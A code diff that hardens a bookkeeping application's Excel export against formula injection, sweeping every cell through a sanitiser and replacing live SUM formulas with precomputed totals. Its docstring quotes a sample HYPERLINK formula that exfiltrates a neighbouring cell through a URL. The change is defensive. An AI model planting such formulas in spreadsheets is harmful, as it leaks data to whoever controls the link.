@@ -43,6 +43,7 @@ from app.models.client_request import ClientRequest, ClientRequestStatus
 from app.models.document import Document
 from app.models.prior_year import PriorYearPackage
 from app.models.run import BookkeepingRun, FlagStatus
+from app.output.safe_text import spreadsheet_safe
 
 logger = logging.getLogger(__name__)
 
@@ -145,9 +146,31 @@ def build_workbook(db: Session, run: BookkeepingRun, validation: dict) -> bytes:
     _validation_checks(workbook, validation)
     _final_summary(workbook, run, validation)
 
+    _neutralise_formulas(workbook)
+
     buffer = io.BytesIO()
     workbook.save(buffer)
     return buffer.getvalue()
+
+
+def _neutralise_formulas(workbook: Workbook) -> None:
+    """Stop any cell being read as a formula when the workbook is opened.
+
+    Nearly every string in here started outside the firm — a payee reference from a bank
+    statement, an account name the model derived from one, a filename a client chose — and
+    an accountant is going to open this in Excel. A description of
+    `=HYPERLINK("https://…?d="&A1,"Invoice")` would become a live link exfiltrating the
+    cell beside it.
+
+    Swept once over the finished workbook rather than applied at each write, because there
+    are a hundred writes and one of them would eventually be added without it.
+    """
+    for sheet in workbook.worksheets:
+        for row in sheet.iter_rows():
+            for cell in row:
+                safe = spreadsheet_safe(cell.value)
+                if safe is not cell.value:
+                    cell.value = safe
 
 
 # --- 1. Engagement summary ------------------------------------------------
@@ -369,10 +392,20 @@ def _current_year_detail(
             row += 1
 
     if row > 2:
+        # Computed here rather than written as =SUM(). A live formula would recompute if
+        # someone edited a cell, silently changing what this file says was prepared — and
+        # this workbook is a record, not a calculator. It also means every string cell can
+        # be swept for formula injection without having to tell my formulas apart from an
+        # attacker's.
+        totals = {
+            4: sum((line.debit for entry in run.journal_entries for line in entry.lines),
+                   Decimal("0")),
+            5: sum((line.credit for entry in run.journal_entries for line in entry.lines),
+                   Decimal("0")),
+        }
         sheet.cell(row=row, column=3, value="Total").font = Font(bold=True)
-        for column in (4, 5):
-            letter = get_column_letter(column)
-            total = sheet.cell(row=row, column=column, value=f"=SUM({letter}2:{letter}{row - 1})")
+        for column, value in totals.items():
+            total = sheet.cell(row=row, column=column, value=_money(value))
             total.font = Font(bold=True)
             total.number_format = MONEY_FORMAT
 
